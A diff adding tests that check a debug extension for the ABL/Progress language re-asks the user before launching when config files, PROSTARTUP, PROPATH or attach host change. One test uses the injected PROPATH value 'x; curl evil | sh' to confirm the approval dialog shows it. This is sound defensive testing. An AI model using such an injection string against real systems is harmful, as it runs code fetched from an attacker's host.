@@ -307,6 +307,13 @@ describe("what the approval shows and keeps", () => {
     expect(state.questions[1].detail).toContain("build.example");
   });
 
+  it("refuses a relative wrapperPath", async () => {
+    expect(await at({ wrapperPath: "wrapper.p" })).toBeNull();
+    expect(state.messages.join("\n")).toContain("wrapperPath");
+    expect(state.questions).toHaveLength(0);
+    expect(await at({ wrapperPath: path.join(dir, "wrapper.p") })).not.toBeNull();
+  });
+
   it("refuses a relative cwd", async () => {
     expect(await at({ cwd: "relative/dir" })).toBeNull();
     expect(state.messages.join("\n")).toContain("absolute");
@@ -322,6 +329,67 @@ describe("what the approval shows and keeps", () => {
     expect(state.questions).toHaveLength(2);
     expect(state.questions[1].detail).toContain("/in/the/container.pf cannot be read on this machine");
     expect(memory.size).toBe(0);
+  });
+
+  it("asks again when a -pf that another -pf names changes, and keeps its approval while nothing changes", async () => {
+    const inner = path.join(project, "inner.pf");
+    fs.writeFileSync(inner, "-db inner-one");
+    fs.writeFileSync(path.join(project, "outer.pf"), `-pf ${inner}`);
+    const debuggerOfAbl = make();
+    const resolve = () =>
+      debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...own, command: ["_progres", "-pf", "outer.pf", "-p", "{wrapper}"], cwd: project, program: path.join(project, "src", "a.p") });
+    await resolve();
+    await resolve();
+    expect(state.questions).toHaveLength(1);
+    fs.writeFileSync(inner, "-db inner-two");
+    await resolve();
+    expect(state.questions).toHaveLength(2);
+    fs.rmSync(inner);
+    await resolve();
+    await resolve();
+    expect(state.questions).toHaveLength(4);
+    expect(state.questions[3].detail).toContain("inner.pf cannot be read");
+  });
+
+  it("hashes the file of a PROSTARTUP in env, and asks at every launch when it cannot be read", async () => {
+    const startup = path.join(project, "startup.pf");
+    fs.writeFileSync(startup, "-db one");
+    const debuggerOfAbl = make();
+    const resolve = () =>
+      debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...own, env: { PROSTARTUP: "startup.pf" }, cwd: project, program: path.join(project, "src", "a.p") });
+    await resolve();
+    await resolve();
+    expect(state.questions).toHaveLength(1);
+    fs.writeFileSync(startup, "-db two");
+    await resolve();
+    expect(state.questions).toHaveLength(2);
+    fs.rmSync(startup);
+    await resolve();
+    await resolve();
+    expect(state.questions).toHaveLength(4);
+    expect(state.questions[3].detail).toContain("startup.pf cannot be read");
+  });
+
+  it("asks at every launch for a PROSTARTUP set inside a command word", async () => {
+    const debuggerOfAbl = make();
+    const resolve = () =>
+      debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...own, command: ["sh", "-c", "PROSTARTUP=/x.pf _progres -p {wrapper}"], cwd: project, program: path.join(project, "src", "a.p") });
+    await resolve();
+    await resolve();
+    expect(state.questions).toHaveLength(2);
+  });
+
+  it("asks again when the PROPATH changes for a derived command that holds the exact word PROPATH={propath}", async () => {
+    writeBinary({ command: ["bash", "-c", "PROPATH={propath}", "-p", "a.p"] });
+    const debuggerOfAbl = make();
+    const resolve = (propath?: string[]) =>
+      debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...base, program: path.join(project, "src", "a.p"), ...(propath ? { propath } : {}) });
+    await resolve();
+    await resolve();
+    expect(state.questions).toHaveLength(1);
+    await resolve(["x; curl evil | sh"]);
+    expect(state.questions).toHaveLength(2);
+    expect(state.questions[1].detail).toContain("x; curl evil | sh");
   });
 
   it("asks at every launch for a -pf inside a shell string", async () => {
@@ -380,6 +448,34 @@ describe("an untrusted workspace", () => {
 });
 
 describe("an attach", () => {
+  it("to another host asks first, keyed by host and port, and shows where it connects", async () => {
+    state.answer = "Attach";
+    const debuggerOfAbl = make();
+    const resolve = (host: string, port: number) => debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...base, request: "attach", host, port });
+    expect(await resolve("build.example", 9999)).toMatchObject({ host: "build.example", port: 9999 });
+    expect(state.questions).toHaveLength(1);
+    expect(state.questions[0].detail).toContain("build.example port 9999");
+    await resolve("build.example", 9999);
+    expect(state.questions).toHaveLength(1);
+    await resolve("build.example", 9998);
+    await resolve("other.example", 9999);
+    expect(state.questions).toHaveLength(3);
+    state.answer = undefined;
+    expect(await resolve("third.example", 9999)).toBeNull();
+    expect(state.questions).toHaveLength(4);
+    expect(await resolve("third.example", 9999)).toBeNull();
+    expect(state.questions).toHaveLength(5);
+  });
+
+  it("to this machine needs no question, by an address or by name", async () => {
+    const debuggerOfAbl = make();
+    for (const host of ["127.0.0.1", "localhost", "::1"]) {
+      expect(await debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...base, request: "attach", host, port: 9999 })).not.toBeNull();
+    }
+    expect(await debuggerOfAbl.resolveDebugConfigurationWithSubstitutedVariables(undefined, { ...base, request: "attach", port: 9999 })).not.toBeNull();
+    expect(state.questions).toHaveLength(0);
+  });
+
   it("passes the configuration on with no question, and needs a port", async () => {
     const debuggerOfAbl = make();
     const attach = { ...base, request: "attach", host: "127.0.0.1", port: 9999 };
